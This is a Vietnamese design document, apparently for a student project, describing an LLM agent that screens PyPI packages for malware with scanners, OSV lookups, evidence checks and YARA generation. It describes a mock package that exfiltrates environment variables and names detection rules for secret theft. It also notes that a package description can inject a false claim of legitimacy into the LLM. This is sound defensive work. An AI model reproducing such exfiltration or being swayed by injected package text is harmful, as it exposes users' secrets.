+    B -->|"không"| B1["CODE: loại nhận định đó,<br/>ghi vào unknowns"]:::code --> C
+    B -->|"có"| C{"CODE: LLM đã<br/>kết luận gì?"}:::code
+    C -->|"độc"| D{"CODE: có bằng chứng<br/>đủ vững không?"}:::code
+    D -->|"không"| D1["CODE: hạ xuống<br/>nghi ngờ / tin cậy thấp"]:::code
+    D -->|"có"| E{"CODE: LLM tự nói<br/>hợp việc của gói?"}:::code
+    E -->|"có, mà OSV/VirusTotal<br/>không xác nhận"| E1["CODE: hạ xuống<br/>nghi ngờ / tin cậy vừa"]:::code
+    E -->|"còn lại"| E2["Giữ: độc"]:::code
+    C -->|"nghi ngờ"| F{"CODE: OSV có mã MAL-<br/>đúng tên gói?"}:::code
+    F -->|"có"| F1["CODE: nâng lên độc"]:::code
+    F -->|"không"| F2["Giữ: nghi ngờ"]:::code
+    C -->|"sạch"| G["Giữ: sạch. CODE ghi 'cần người xem lại'<br/>nếu có dấu hiệu mạnh, hạ tin cậy nếu chưa quét"]:::code
+    D1 --> H
+    E1 --> H
+    E2 --> H
+    F1 --> H
+    F2 --> H
+    G --> H["CODE: điền file, dòng, IOC, ATT&CK, họ"]:::code
+    H --> I(["Báo cáo. Nếu là độc thì sinh YARA (sơ đồ 7)"]):::io
+    classDef code fill:#dbeafe,stroke:#1d4ed8,color:#0b1f4d
+    classDef llm fill:#ffedd5,stroke:#c2410c,color:#4a1a05,stroke-width:2px
+    classDef tool fill:#dcfce7,stroke:#15803d,color:#06331a
+    classDef io fill:#f3f4f6,stroke:#4b5563,color:#111827
+```
+
+"Bằng chứng đủ vững" là có rule mạnh, có OSV/VirusTotal xác nhận, hoặc LLM trích đúng dấu hiệu cụ thể trong mã. Chỉ có "gọi mạng", "đọc file" thì chưa đủ.
+
+### Bước 7. Sinh luật YARA (code)
+
+Chỉ làm khi kết luận là độc. Code dựng luật từ địa chỉ và dòng mã có thật, chỉnh tối đa 3 lần trên kho tham chiếu, rồi chấm một lần trên gói khác.
+
+**Sơ đồ 7. Sinh và chấm luật YARA**
+
+```mermaid
+%%{init: {"flowchart": {"wrappingWidth": 420}}}%%
+flowchart TD
+    A["CODE: lấy địa chỉ, dòng mã, tên hàm<br/>đã có bằng chứng"]:::code --> A1{"CODE: có đủ chuỗi<br/>đặc trưng không?"}:::code
+    A1 -->|"không"| X(["Bỏ qua, ghi lý do"]):::io
+    A1 -->|"có"| B["CODE: ghép thành luật YARA"]:::code
+    B --> C["CÔNG CỤ: yara_generate_test<br/>thử luật trên kho tham chiếu"]:::tool
+    C --> D{"CODE: đạt mục tiêu,<br/>hoặc đã thử 3 lần,<br/>hoặc hết mức để chỉnh?"}:::code
+    D -->|"chưa, bắt nhầm gói sạch"| E["CODE: siết điều kiện"]:::code --> B
+    D -->|"chưa, sót mẫu độc"| F["CODE: nới điều kiện"]:::code --> B
+    D -->|"rồi"| G["CODE: giữ luật tốt nhất"]:::code
+    G --> H["CÔNG CỤ: yara_generate_test<br/>chấm 1 lần trên gói chấm"]:::tool
+    H --> I(["Ghi luật, TPR và FPR vào báo cáo"]):::io
+    classDef code fill:#dbeafe,stroke:#1d4ed8,color:#0b1f4d
+    classDef llm fill:#ffedd5,stroke:#c2410c,color:#4a1a05,stroke-width:2px
+    classDef tool fill:#dcfce7,stroke:#15803d,color:#06331a
+    classDef io fill:#f3f4f6,stroke:#4b5563,color:#111827
+```
+
+### Dữ liệu được lưu thế nào (ERD)
+
+ERD (sơ đồ thực thể – quan hệ) cho biết **có những dữ liệu gì và nối với nhau ra sao**, còn thứ tự các bước thì xem sơ đồ 1 đến 7. Chương trình không dùng cơ sở dữ liệu, các bảng dưới đây là dữ liệu trong bộ nhớ, file nhật ký `.jsonl` và báo cáo JSON. Tên bảng do tao đặt cho dễ đọc. Cột cuối ghi **ai tạo ra** ô dữ liệu đó.
+
+**Sơ đồ 9a. Dữ liệu trong một lần chạy**
+
+```mermaid
+erDiagram
+    GOI ||--o{ LAN_CHAY : "được phân tích"
+    LAN_CHAY ||--|| TRIAGE : "xếp mức"
+    LAN_CHAY ||--|{ BUOC : "ghi nhật ký"
+    LAN_CHAY ||--o{ BANG_CHUNG : "gom được"
+    LAN_CHAY ||--|| BAO_CAO : "cho ra"
+    GOI {
+        string sha256 PK "CODE tính"
+        string name "read_metadata"
+        string version "read_metadata"
+    }
+    LAN_CHAY {
+        string log_file PK "CODE đặt tên"
+        int steps "CODE đếm"
+        int tokens "CODE đếm"
+    }
+    TRIAGE {
+        string level "CODE: low, medium, high"
+        int score "CODE cộng điểm"
+        list allowed_tools "CODE mở theo mức"
+        int max_steps "CODE: 4, 8, 12"
+    }
+    BUOC {
+        int step "CODE đánh số"
+        string thought "LLM viết, CODE không kiểm"
+        string action "LLM chọn, hoặc CODE tự chạy"
+        json action_input "LLM điền, CODE kiểm"
+        string observation_summary "CÔNG CỤ trả, CODE rút gọn"
+    }
+    BANG_CHUNG {
+        string id PK "CODE: E1, E2..."
+        string tool "công cụ tìm ra"
+        string file "CÔNG CỤ báo"
+        int line "CÔNG CỤ báo"
+        string text "CODE đọc từ file"
+        bool strong "CODE đánh dấu"
+    }
+```
+
+**Sơ đồ 9b. Báo cáo nối về bằng chứng**
+
+```mermaid
+erDiagram
+    BAO_CAO ||--o{ HANH_VI : "gồm"
+    BAO_CAO ||--o{ IOC : "gồm"
+    BAO_CAO ||--o{ ATTACK : "gồm"
+    BAO_CAO ||--o| LUAT_YARA : "có nếu là độc"
+    HANH_VI }o--|{ BANG_CHUNG : "phải trích"
+    IOC |o--|| BANG_CHUNG : "lấy từ"
+    BAO_CAO {
+        string verdict "LLM kết luận, CODE có thể sửa"
+        string behavior_type "LLM chọn, CODE điền nếu thiếu"
+        string family_name "CODE, từ fuzzy_similarity"
+        list unknowns "LLM và CODE ghi"
+    }
+    HANH_VI {
+        string description "LLM viết"
+        list evidence_ids FK "LLM trích, CODE kiểm"
+    }
+    IOC {
+        string type "CODE điền"
+        string value "CODE điền"
+        string added_by "có khi CODE tự thêm"
+    }
+    ATTACK {
+        string id "CODE tra từ rule"
+        string evidence "CODE điền"
+    }
+    LUAT_YARA {
+        string yara_rule "CODE dựng"
+        float tpr "yara_generate_test đo"
+        float fpr "yara_generate_test đo"
+    }
+```
+
+Quan hệ quan trọng nhất là **HANH_VI phải trích BANG_CHUNG**: hành vi không nối được về mã E nào thì bị loại khỏi báo cáo.
+
+---
+
+## 6. Từ công cụ này sang công cụ khác
+
+### 6.1. Mỗi lần chuyển đều đi qua 5 việc
+
+```
+Công cụ A chạy xong
+   │
+   ├─ (1) CODE rút gọn kết quả, đánh số bằng chứng E
+   ├─ (2) CODE xem dấu hiệu có mạnh hơn không ──► nâng mức, mở thêm công cụ
+   ├─ (3) CODE xem đã đủ để dừng chưa ─────────► đủ thì sang bước xem mã, không gọi thêm
+   │
+   ├─ (4) LLM đọc bằng chứng, chọn công cụ B, ghi lý do vào "thought"
+   │
+   └─ (5) CODE kiểm lựa chọn: có trong danh sách? đang mở? có gọi lặp không?
+            └──► hợp lệ thì chạy công cụ B
+```
+
+### 6.2. Bảng chuyển chi tiết
+
+**Sơ đồ 4a. Sau khi chạy hai máy quét**
+
+```mermaid
+%%{init: {"flowchart": {"wrappingWidth": 420}}}%%
+flowchart TD
+    S["CÔNG CỤ: semgrep_scan"]:::tool --> S1{"CODE: có ERROR,<br/>hoặc từ 3 phát hiện?"}:::code
+    S1 -->|"có"| UP1["CODE: đưa mức lên high"]:::code
+    S1 -->|"không"| L
+    UP1 --> S2{"CODE: ERROR có loại hành vi<br/>và nằm ở setup.py / __init__.py?"}:::code
+    S2 -->|"có"| V["CODE: dừng gọi công cụ,<br/>chuyển sang xem lại mã"]:::code
+    S2 -->|"không"| L
+    G["CÔNG CỤ: guarddog_scan"]:::tool --> G1{"CODE: có rule trong<br/>danh sách mạnh?"}:::code
+    G1 -->|"có"| UP2["CODE: đưa mức lên high"]:::code --> V
+    G1 -->|"không"| G2{"CODE: từ 2 rule threat-*?"}:::code
+    G2 -->|"có"| UP3["CODE: đưa mức lên high"]:::code --> L
+    G2 -->|"không"| L
+    L["LLM: đọc bằng chứng mới rồi tự chọn:<br/>read_file, máy quét còn lại,<br/>hash_lookup hoặc kết luận"]:::llm
+    classDef code fill:#dbeafe,stroke:#1d4ed8,color:#0b1f4d
+    classDef llm fill:#ffedd5,stroke:#c2410c,color:#4a1a05,stroke-width:2px
+    classDef tool fill:#dcfce7,stroke:#15803d,color:#06331a
+    classDef io fill:#f3f4f6,stroke:#4b5563,color:#111827
+```
+
+**Sơ đồ 4b. Sau khi chạy các công cụ còn lại**
+
+```mermaid
+%%{init: {"flowchart": {"wrappingWidth": 420}}}%%
+flowchart TD
+    H["CÔNG CỤ: hash_lookup"]:::tool --> H1{"CODE: OSV có mã MAL-<br/>đúng tên gói này?"}:::code
+    H1 -->|"không"| L
+    H1 -->|"có"| H3["CODE: đưa mức lên high,<br/>tự gọi semgrep_scan nếu chưa quét"]:::code
+    H3 --> H4{"CODE: có bằng chứng<br/>trong mã chưa?"}:::code
+    H4 -->|"có"| V["CODE: dừng gọi công cụ,<br/>chuyển sang xem lại mã"]:::code
+    H4 -->|"chưa"| H5["CODE: nhắc LLM là mới chỉ<br/>có kết quả tra cứu"]:::code --> L
+    D["CÔNG CỤ: decode_string"]:::tool --> D1{"CODE: giải ra<br/>URL / IP / webhook?"}:::code
+    D1 -->|"có"| UP["CODE: đưa mức lên high"]:::code --> L
+    D1 -->|"không"| L
+    R["CÔNG CỤ: read_file"]:::tool --> L
+    T["CÔNG CỤ: check_typosquat"]:::tool --> L
+    F["CÔNG CỤ: fuzzy_similarity"]:::tool --> L
+    L["LLM: đọc bằng chứng mới<br/>rồi tự chọn bước tiếp"]:::llm
+    classDef code fill:#dbeafe,stroke:#1d4ed8,color:#0b1f4d
+    classDef llm fill:#ffedd5,stroke:#c2410c,color:#4a1a05,stroke-width:2px
+    classDef tool fill:#dcfce7,stroke:#15803d,color:#06331a
+    classDef io fill:#f3f4f6,stroke:#4b5563,color:#111827
+```
+
+"Code" nghĩa là luật cố định, lần nào cũng vậy. "LLM" nghĩa là mô hình tự chọn, cột cuối là lý do mình mong đợi.
+
+| Vừa chạy | Phát hiện | Đi tiếp đâu | Ai quyết | Vì sao |
+|---|---|---|---|---|
+| `read_metadata` | bất kỳ | Triage | Code | Luôn làm đầu tiên, không tốn token |
+| Triage | mức low | **Tự chạy** `semgrep_scan` | Code | Quét nhanh có thể bỏ sót |
+| Triage | mức low, Semgrep không thấy gì | `hash_lookup`, `check_typosquat`, `read_file` hoặc kết luận | LLM | Mã ít dấu hiệu nên hỏi nguồn bên ngoài |
+| Triage | có lời gọi đáng ngờ | `semgrep_scan` hoặc `guarddog_scan` | LLM | Cần xác nhận dấu hiệu thô |
+| Triage | có chuỗi mã hóa | `decode_string` hoặc máy quét | LLM | Cần biết chuỗi giấu gì |
+| `semgrep_scan` | có rule mức ERROR, hoặc từ 3 phát hiện | Nâng lên high | Code | Dấu hiệu mạnh hơn |
+| `semgrep_scan` | mức high + ERROR có ghi loại hành vi, nằm ở `setup.py` hoặc `__init__.py` | Bước xem mã | Code | Mã đáng ngờ ở chỗ tự chạy |
+| `semgrep_scan` | ERROR nằm ở file khác | `read_file` đúng dòng đó, hoặc `guarddog_scan` | LLM | Chưa rõ đoạn đó có được chạy không |
+| `guarddog_scan` | một rule trong danh sách mạnh | Nâng lên high, sang bước xem mã | Code | Rule ít trúng gói sạch |
+| `guarddog_scan` | từ 2 rule `threat-*` nhưng không rule nào trong danh sách mạnh | Nâng lên high, LLM chọn tiếp | Code nâng, LLM chọn | Đáng nghi hơn nhưng chưa đủ để dừng |
+| `guarddog_scan` | chỉ có `capability-*` | Công cụ khác, hoặc kết luận | LLM | Chỉ nói gói *có thể* đọc file, gọi mạng |
+| Máy quét | không thấy gì | `read_file`, `hash_lookup`, hoặc kết luận | LLM | Tùy còn dấu hiệu nào chưa rõ |
+| `read_file` | thấy chuỗi mã hóa | `decode_string` | LLM | Đọc mã chưa đủ |
+| `decode_string` | ra URL hoặc IP | Nâng lên high | Code | Giấu địa chỉ là dấu hiệu mạnh |
+| `hash_lookup` | OSV có mã `MAL-` đúng tên gói | **Tự chạy** `semgrep_scan` | Code | Có người báo rồi nhưng mình vẫn phải thấy trong mã |
+| `hash_lookup` | không ai báo | Công cụ khác, hoặc kết luận | LLM | Không có báo cáo không có nghĩa là sạch |
+| LLM kết luận "nghi ngờ" | chưa tra `hash_lookup` | Nhắc LLM tra (nếu còn bước) | Code nhắc | Tra rồi có thể rõ hơn |
+| LLM kết luận | chưa xem đoạn mã bị báo | Bước xem mã, hỏi lại một lần | Code | Chống kết luận theo tên rule |
+| LLM kết luận "độc" | chưa chạy Semgrep, fuzzy | Tự chạy bổ sung | Code | Để điền ATT&CK và họ mã độc |
+
+Lưu ý: lần chạy 200 gói sẽ tắt OSV (`--no-osv`), vì mẫu độc trong bộ có thể đã nằm sẵn trên OSV và agent chỉ cần tra là ra đáp án. Khi đó các dòng về OSV trong bảng không xảy ra.
+
+### 6.3. Nếu LLM chọn sai
+
+| LLM làm gì | Code xử lý |
+|---|---|
+| Gọi công cụ không có trong danh sách | Từ chối, báo lỗi cho LLM |
+| Gọi công cụ chưa được mở ở mức này | Từ chối, nêu các công cụ được chọn |
+| Đưa đường dẫn ra ngoài thư mục gói | Chặn |
+| Gọi lại công cụ cũ y hệt | Lần đầu nhắc, lần hai thì còn một bước để kết luận |
+| Đọc file quá 3 lần | Chặn, bảo dùng máy quét hoặc kết luận |
+| Trả JSON hỏng 2 lần liền | Dừng, yêu cầu kết luận ngắn |
+| Hết bước mà chưa kết luận | Thêm một lượt chỉ để kết luận |
+
+---
+
+## 7. Hai ví dụ chạy thật
+
+Phần **code và công cụ** dưới đây là chạy thật. Phần **LLM trả lời là tao viết sẵn**, vì ở đây không có Ollama. Ví dụ cho thấy hệ thống xử lý ra sao, không chứng minh Qwen sẽ trả lời như vậy.
+
+### 7.1. Gói giả làm mã độc
+
+Gói tự nhận là "Simple HTTP helper", khi import thì gửi biến môi trường tới một địa chỉ giấu bằng base64.
+
+| Bước | Ai | Chuyện gì xảy ra |
+|---|---|---|
+| 0 | Code | Triage thấy giải mã (E1), đọc biến môi trường (E2), gọi mạng (E3). Chỉ có **4 điểm**, nhưng vừa giải mã vừa gọi mạng nên lên **high** |
+| 1 | LLM | Chọn `semgrep_scan`. Lý do ghi lại: "E1, E2: có giải mã rồi gọi mạng trong `__init__.py`, cần xác nhận hành vi" |
+| 1 | Code | Semgrep báo **E4** `cmp198-env-exfil` ở `__init__.py` dòng 9. Mức high + ERROR + file tự chạy, nên chuyển sang bước xem mã |
+| 1 | Code | Đưa đoạn mã dòng 7-9 (**E5**), ghi "tự chạy khi file này được import", hỏi 3 câu |
+| 2 | LLM | Chưa biết gửi đi đâu, dùng lượt gọi thêm: `decode_string` |
+| 2 | Code | Ra địa chỉ thật (**E6**, **E7**) |
+| 3 | LLM | Kết luận độc, trích E5. Tao cố ý cho nó bịa thêm: "đào tiền ảo" trích **E99**, và một địa chỉ không có thật |
+| 3 | Code | **Loại cả hai chỗ bịa**, ghi vào `unknowns` là "không có bằng chứng từ tool". Giữ hành vi có E5, tự thêm địa chỉ thật từ E7 |
+
+**Sơ đồ 8. Ví dụ 7.1 theo thứ tự thời gian**
+
+```mermaid
+sequenceDiagram
+    autonumber
+    participant C as CODE
+    participant L as LLM (trả lời viết sẵn)
+    participant T as CÔNG CỤ
+    C->>T: read_metadata
+    T-->>C: thông tin gói
+    Note over C,L: Quét nhanh: E1 giải mã, E2 đọc biến môi trường, E3 gọi mạng<br/>4 điểm, nhưng giải mã đi cùng gọi mạng nên lên HIGH
+    C->>L: E1, E2, E3 và danh sách công cụ đang mở
+    L->>C: Chọn semgrep_scan, lý do: cần xác nhận hành vi
+    Note over C,L: Kiểm: công cụ đang mở, chưa gọi trùng
+    C->>T: semgrep_scan
+    T-->>C: cmp198-env-exfil ERROR, __init__.py dòng 9
+    Note over C,L: Đánh số E4. High + ERROR + file tự chạy: dừng quét
+    C->>L: E5 là đoạn mã dòng 7-9, tự chạy khi import. Hỏi 3 câu
+    L->>C: Chưa biết gửi đi đâu, xin gọi decode_string
+    C->>T: decode_string
+    T-->>C: địa chỉ thật của nơi nhận
+    Note over C,L: Đánh số E6, E7
+    C->>L: E6, E7
+    L->>C: Kết luận độc, trích E5. Kèm 2 chỗ bịa: E99 và một địa chỉ lạ
+    Note over C,L: E99 không có, địa chỉ lạ không có: loại cả hai<br/>Tự thêm IOC từ E7 và mã ATT&CK
+    Note over C,L: Báo cáo: độc, stealer, tin cậy cao
+```
+
+Ô vàng là việc CODE tự làm.
+
+### 7.2. Gói sạch `whatismyip` bị báo nhầm
+
+Gói này thật sự dùng để xem IP của máy.
+
+| Bước | Ai | Chuyện gì xảy ra |
+|---|---|---|
+| 0 | Code | 5 điểm, mức medium |
+| 1 | LLM | Chọn `guarddog_scan` |
+| 1 | Code | GuardDog báo `threat-network-exfil-sysinfo` (gửi thông tin máy). Lên high, chuyển sang bước xem mã |
+| 1 | Code | Đưa đoạn mã, ghi hai điều có lợi cho gói: hàm này **không tự chạy**, và gói **tự mô tả là công cụ lấy IP** |
+| 2 | LLM | Tao cho nó trả lời tự mâu thuẫn: "hợp chức năng" nhưng vẫn kết luận "độc" |
+| 2 | Code | Thấy mâu thuẫn, hạ xuống **nghi ngờ** và ghi "cần người xem lại" |
+
+Ví dụ này từng lộ một lỗi: code đưa cả link StackOverflow trong comment vào danh sách IOC. Lỗi đã sửa ngày 29/12, địa chỉ chỉ nằm trong comment không còn được tính.
+
+---
+
+## 8. Làm sao biết LLM chọn hợp lý, không ngẫu nhiên hay bịa?
+
+Câu này gồm ba câu nhỏ, mỗi câu trả lời khác nhau.
+
+### 8.1. Có ngẫu nhiên không?
+
+Gần như không. Qwen chạy với `temperature=0` và `seed=0`, tức là luôn lấy từ có xác suất cao nhất. Cùng đầu vào thì thường ra cùng kết quả. Mình kiểm bằng cách chạy 3 lần và so.
+
+Nhưng **ổn định không có nghĩa là đúng**: nó có thể sai giống nhau cả 3 lần.
+
+### 8.2. Có bịa bằng chứng không?
+
+Phần này code kiểm được:
+
+| LLM bịa kiểu gì | Code làm gì |
+|---|---|
+| Trích mã E không tồn tại | Loại hành vi đó, đếm vào `unsupported_claims` |
+| Nêu địa chỉ không có trong kết quả công cụ nào | Loại |
+| Tự đặt tên họ, ATT&CK, luật YARA | Bỏ qua, code tự điền |
+| Nói "độc" mà chỉ dựa vào dấu hiệu chung (gọi mạng, đọc file) | Hạ xuống "nghi ngờ" |
+| Nói "độc" nhưng tự trả lời là hợp chức năng | Hạ xuống "nghi ngờ" (trừ khi OSV/VirusTotal đã xác nhận) |
+| Nói "sạch" trong khi có dấu hiệu mạnh | Giữ nguyên, ghi "cần người xem lại" |
+
+### 8.3. Lý do chọn công cụ có hợp lý không?
+
+LLM bắt buộc ghi `thought`: bằng chứng nào hoặc câu hỏi nào khiến nó chọn công cụ này. Câu đó nằm trong nhật ký `logs/*.jsonl`.
+
+**Nhưng phải nói thẳng: hiện code chỉ ghi lại `thought`, không kiểm nó đúng hay sai.** `thought` là lời LLM tự kể, có thể nghe hợp lý mà không phải lý do thật. Ví dụ 7.1 có đúng lỗi này: `thought` ghi E2 là gọi mạng, trong khi E2 là đọc biến môi trường, còn gọi mạng là E3. Code vẫn cho qua.
+
+Nếu thầy hỏi, đừng trả lời "có thought nên biết là hợp lý".
+
+Cái mình có hiện nay là **khung giới hạn**: LLM chỉ chọn trong các công cụ đang mở, không gọi lặp mãi, và những lần chuyển quan trọng nhất (dừng, xem mã, quét sau khi có OSV) do code quyết. Chọn dở thì tốn bước, còn bằng chứng bịa vẫn bị loại.
+
+### 8.4. Cách chứng minh, đề xuất làm thêm
+
+**Cách 1: chấm từng lần chọn từ nhật ký.** Một lần chọn là *hợp lý* khi đủ hai điều:
+- `thought` nhắc tới bằng chứng **đã có trước đó**;
+- công cụ được chọn đúng với tình huống theo bảng này:
+
+| Chọn | Chỉ hợp lý khi trước đó |
+|---|---|
+| `semgrep_scan`, `guarddog_scan` | Có dấu hiệu trong mã, và chưa quét bằng công cụ đó |
+| `read_file` | Có bằng chứng trỏ tới đúng file đó |
+| `decode_string` | Chuỗi đem giải có thật trong gói |
+| `hash_lookup` | Mã ít dấu hiệu, hoặc đang phân vân |
+| `check_typosquat` | Tên gói lạ hoặc giống gói khác |
+
+> Tỉ lệ chọn hợp lý = số lần hợp lý / tổng số lần LLM chọn công cụ
+
+**Cách 2: so với chọn bừa.** Cho máy bốc ngẫu nhiên một công cụ đang mở, ở đúng các tình huống đó, rồi chấm cùng tiêu chí. LLM hơn hẳn thì mới nói được là nó không chọn bừa. Đây là câu trả lời mạnh nhất cho thầy.
+
+**Cách 3: đổi đầu vào xem có đổi theo không.** Lấy một gói có chuỗi base64, xóa chuỗi đó rồi chạy lại. Nếu LLM vẫn gọi `decode_string` thì nó đang làm theo thói quen, không theo bằng chứng.
+
+Cả ba cách **chưa làm**. Cách 1 và 2 chỉ cần nhật ký của lần chạy 200 gói, không phải chạy lại Qwen.
+
+---
+
+## 9. Đã có số liệu gì
+
+| Đo gì | Kết quả | Hiểu thế nào |
+|---|---|---|
+| Máy quét, 25 gói độc chọn đầu tiên | 23/25 đủ dấu hiệu để dừng sớm | Chưa phải agent kết luận đúng |
+| Máy quét, 75 gói độc thêm sau | 53/75 | Đo trước khi sửa rule `cmp198-env-exfil` và trước đợt sửa quét nhanh 29/12, cần đo lại trong VM |
+| Máy quét, 25 gói sạch chọn đầu tiên | 0/25 bị dừng sớm nhầm | Danh sách rule dừng sớm được chọn khi đã xem bộ này, nên số có thể đẹp hơn thực tế |
+| Máy quét, 75 gói sạch thêm sau | 3/75 bị dừng sớm nhầm (trước 29/12 là 5/75) | knockknock, pyminifier, whatismyip. Đo ngày 29/12 trên code mới nhất |
+| Agent có Qwen, 8 gói thử | Độc đúng 3/3, sạch bị báo nhầm 4/5 | Đo **trước khi** có bước xem mã; 3 gói sạch cố ý chọn ca khó. Ghi chép không tách 4 gói báo nhầm thành độc hay nghi ngờ |
+| Thời gian, gói suyo 1.1.1 | 1.128 giây xuống 288 giây | Chỉ một gói, và đo trước khi có bước xem mã |
+
+**Dừng sớm không phải là kết luận.** Bốn dòng đầu chỉ nói máy quét thấy dấu hiệu mạnh, LLM vẫn có thể kết luận độc, nghi ngờ hoặc sạch.
+
+**Cách chấm khi agent nói "nghi ngờ":**
+
+| Gói thật là | Chấm chặt (đúng nhãn) | Chấm theo cảnh báo |
+|---|---|---|
+| Độc | Sai | Đúng, vì đã cảnh báo |
+| Sạch | Sai | Báo nhầm |
+
+Kết quả 200 gói sẽ báo cáo theo bảng này, không gộp "nghi ngờ" vào hai nhãn kia:
+
+| Gói thật là | Agent nói độc | Agent nói nghi ngờ | Agent nói sạch |
+|---|---|---|---|
+| Độc (100) | chưa có | chưa có | chưa có |
+| Sạch (100) | chưa có | chưa có | chưa có |
+
+**Chưa có:** kết quả agent trên 200 gói, tỉ lệ bịa, độ ổn định qua 3 lần, kết quả prompt injection trên code mới, tỉ lệ chọn công cụ hợp lý.
+
+---
+
+## 10. Điểm yếu cần biết trước
+
+1. **LLM có thể hiểu sai đoạn mã thật.** Code biết E5 có thật, không biết câu mô tả E5 có đúng không. Phải chấm tay.
+2. **Lý do chọn công cụ chưa được kiểm** (mục 8.3).
+3. **Danh sách IOC có rác.** Khi kết luận độc hoặc nghi ngờ, code tự thêm mọi địa chỉ nằm trong file có bằng chứng. Link trong comment đã được loại, nhưng link hợp lệ trong mã và docstring vẫn lọt vào. Chỗ này làm giảm điểm chính xác của IOC.
+4. **Đã có một rule mạnh thì kết luận "độc" không bị hạ vì thiếu trích dẫn**, kể cả khi LLM trích sai. Hành vi trích sai vẫn bị loại, nhưng nhãn "độc" thì giữ.
+5. **Gói có thể nói dối trong phần mô tả** để LLM trả lời "hợp chức năng", khi đó kết luận bị hạ xuống "nghi ngờ". Phải đo bằng bộ prompt injection.
+6. **Quét nhanh không phủ hết mọi lời gọi nguy hiểm.** Gói lọt xuống mức low chỉ còn Semgrep quét. Cả hai cùng không thấy gì thì gói độc có thể được kết luận lành.
+7. **Triage không tách được độc và sạch**, chỉ dùng để mở công cụ.
+8. **Luật YARA chưa được chấm trên đủ 200 gói.** Code đang chấm mọi luật trên thư mục `data/malicious` và `data/benign`, tức là 25 gói độc và 25 gói sạch chọn đầu tiên. Luật sinh từ 75 gói độc thêm sau thường không có mẫu cùng họ ở đó, nên phải so tạm với mẫu cùng loại hành vi. Vì vậy có thêm `python -m eval.yara_sweep <thư mục kết quả>`: sau khi chạy xong, nó đem mọi luật quét lại cả 200 gói và chỉ tính gói khác với gói sinh ra luật.
+
+---
+
+## 11. Câu thầy có thể hỏi
+
+**Đã có Semgrep, GuardDog sao còn cần LLM?**
+Máy quét chỉ biết "khớp mẫu". Nó báo `whatismyip` là gửi thông tin máy, trong khi đó đúng là việc của gói. Cần LLM đọc ngữ cảnh để phân biệt.
+
+**Có LLM sao còn cần Semgrep, GuardDog?**
+LLM 7B không đọc hết được gói lớn và có thể bịa. Máy quét chỉ đúng chỗ cần đọc và cho bằng chứng để kiểm lại LLM.
+
+**Agent có thật sự tự quyết không, hay code quyết hết?**
+Cả hai. LLM chọn công cụ và kết luận. Code giới hạn lựa chọn, bắt xem mã và kiểm bằng chứng. Mình cố ý làm vậy vì mô hình 7B để tự do thì hay đi lạc và gọi lặp.
+
+**Sao biết LLM không bịa?**
+Mỗi hành vi phải trích mã E có thật, không có thì bị loại. Nhưng mô tả bằng lời vẫn phải chấm tay, và tỉ lệ bịa chưa đo xong.
+
+**Sao biết nó chọn công cụ hợp lý?**
+Hiện có nhật ký ghi lý do và khung giới hạn. Muốn chứng minh thì chấm từng lần chọn và so với bốc ngẫu nhiên (mục 8.4).
+
+**Vì sao cho 3 điểm, 2 điểm, mốc 8?**
+Điểm đặt theo độ hiếm của dấu hiệu ở gói sạch, mốc đặt thấp để tránh bỏ sót. Đây là số kinh nghiệm, nhóm có đo lại tần suất để kiểm tra (bước 2, mục "Vì sao đặt điểm và mốc như vậy").
+
+**Sao có nhãn "nghi ngờ", không chia hẳn độc và sạch?**
+Để agent không phải đoán bừa khi thiếu bằng chứng. Nó không được lợi khi chấm: chấm chặt thì "nghi ngờ" luôn sai, chấm theo cảnh báo thì gói sạch bị "nghi ngờ" vẫn tính là báo nhầm.
+
+**Dừng sớm có làm kết luận sai không?**
+Dừng sớm chỉ là ngừng gọi thêm công cụ. LLM vẫn phải xem mã rồi mới kết luận, và có thể kết luận là sạch.
+
+---
+
+## 12. Thuật ngữ
+
+| Từ | Nghĩa |
+|---|---|
+| Agent | Chương trình cho LLM tự chọn công cụ để giải quyết việc |
+| ReAct | Vòng lặp Suy nghĩ – Hành động – Quan sát |
+| Observation | Kết quả công cụ đưa lại cho LLM đọc |
+| Triage | Phân loại sơ bộ xem gói đáng nghi tới đâu |
+| IOC | Dấu vết của mã độc: URL, IP, tên miền, webhook |
+| ATT&CK | Bảng mã các kỹ thuật tấn công của MITRE |
+| YARA | Luật để nhận ra file mã độc cùng loại |
+| Typosquat | Đặt tên nhái gói nổi tiếng |
+| Prompt injection | Chèn câu lệnh vào dữ liệu để lừa LLM |
+| Dừng sớm | Đủ dấu hiệu nên không gọi thêm công cụ, chuyển sang xem mã và kết luận |
+| Họ mã độc | Nhóm mẫu cùng tác giả hoặc cùng bộ mã |
+
+## 13. Muốn xem code thì mở file nào
+
+| Muốn hiểu | File |
+|---|---|
+| Vòng lặp, chuyển bước, kiểm cuối | `agent/react_loop.py` |
+| Chấm điểm, mức nghi ngờ, nâng mức, dừng sớm | `agent/triage.py` |
+| Đánh số bằng chứng, loại nhận định bịa | `agent/evidence.py` |
+| Bước xem mã | `agent/verify.py` |
+| Câu lệnh gửi cho LLM | `agent/prompts.py` |
+| Sinh luật YARA | `agent/yara_post.py` |
+| Danh sách công cụ được phép | `tools/registry.py` |
+| Rule Semgrep của nhóm | `rules/semgrep/pypi_malicious.yml` |
+| Nhật ký từng lần chạy | `logs/*.jsonl` |
